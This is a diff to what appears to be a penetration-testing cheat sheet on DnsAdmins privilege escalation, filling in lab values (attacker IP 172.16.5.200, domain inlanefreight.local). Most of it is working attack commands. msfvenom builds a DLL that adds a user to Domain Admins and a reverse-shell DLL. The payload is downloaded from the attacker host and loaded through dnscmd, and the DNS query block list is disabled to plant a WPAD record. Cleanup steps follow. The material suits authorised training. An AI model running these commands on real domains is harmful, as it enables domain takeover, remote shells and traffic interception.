@@ -99,21 +99,21 @@ dnscmd.exe /config /serverlevelplugindll C:\temp\test.dll
 ```bash
 # 1. Generate Payload (Attack Machine)
 # Example: Add user to Domain Admins
-msfvenom -p windows/x64/exec cmd='net group "Domain Admins" <USER> /add /domain' -f dll -o adduser.dll
+msfvenom -p windows/x64/exec cmd='net group "Domain Admins" forend /add /domain' -f dll -o adduser.dll
 
 # Example: Reverse Shell
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=443 -f dll -o rev.dll
+msfvenom -p windows/x64/shell_reverse_tcp LHOST=172.16.5.200 LPORT=443 -f dll -o rev.dll
 ```
 
 ```powershell
 # 2. Download to Target (Target Machine)
-Invoke-WebRequest -Uri "http://<ATTACKER_IP>/adduser.dll" -OutFile "C:\Users\<USER>\adduser.dll"
+Invoke-WebRequest -Uri "http://172.16.5.200/adduser.dll" -OutFile "C:\Users\forend\adduser.dll"
 ```
 
 ```cmd
 # 3. Configure DNS to load the DLL (Target Machine)
-dnscmd.exe /config /serverlevelplugindll C:\Users\<USER>\adduser.dll
-# OR via UNC path: dnscmd.exe /config /serverlevelplugindll \\<ATTACKER_IP>\share\adduser.dll
+dnscmd.exe /config /serverlevelplugindll C:\Users\forend\adduser.dll
+# OR via UNC path: dnscmd.exe /config /serverlevelplugindll \\172.16.5.200\share\adduser.dll
 
 # 4. Restart DNS Service to trigger execution
 sc stop dns
@@ -136,7 +136,7 @@ sc start dns
 Set-DnsServerGlobalQueryBlockList -Enable $false -ComputerName <DC_NAME>
 
 # 2. Create a WPAD record pointing to your attacker machine
-Add-DnsServerResourceRecordA -Name wpad -ZoneName <DOMAIN> -ComputerName <DC_NAME> -IPv4Address <ATTACKER_IP>
+Add-DnsServerResourceRecordA -Name wpad -ZoneName inlanefreight.local -ComputerName <DC_NAME> -IPv4Address 172.16.5.200
 ```
 
 ### NEXT
@@ -170,18 +170,18 @@ whoami /priv
 ### ACTION
 ```cmd
 # 1. Remove the malicious registry key
-reg delete \\<DC_IP>\HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters /v ServerLevelPluginDll /f
+reg delete \\172.16.5.5\HKLM\SYSTEM\CurrentControlSet\Services\DNS\Parameters /v ServerLevelPluginDll /f
 
 # 2. Restart DNS service cleanly to restore normal operation
 sc start dns
 
 # 3. Verify DNS functionality
 nslookup localhost
-nslookup <DOMAIN>
+nslookup inlanefreight.local
 
 # 4. (If WPAD was used) Restore Global Query Block List
 Set-DnsServerGlobalQueryBlockList -Enable $true -ComputerName <DC_NAME>
-Remove-DnsServerResourceRecord -ZoneName <DOMAIN> -RRType A -Name wpad
+Remove-DnsServerResourceRecord -ZoneName inlanefreight.local -RRType A -Name wpad
 ```
 
 ---
@@ -211,7 +211,7 @@ DNSADMINS ESCALATION
 |Set Plugin|`dnscmd.exe /config /serverlevelplugindll C:\path\to\payload.dll`|
 |Restart DNS|`sc stop dns` → `sc start dns`|
 |Verify Escalation|`net group "Domain Admins" /domain`|
-|Cleanup Registry|`reg delete \\<DC>\HKLM\SYSTEM\...\DNS\Parameters /v ServerLevelPluginDll /f`|
+|Cleanup Registry|`reg delete \\ACADEMY-EA-DC01\HKLM\SYSTEM\...\DNS\Parameters /v ServerLevelPluginDll /f`|
 |WPAD Disable Block|`Set-DnsServerGlobalQueryBlockList -Enable $false`|
 
 ---
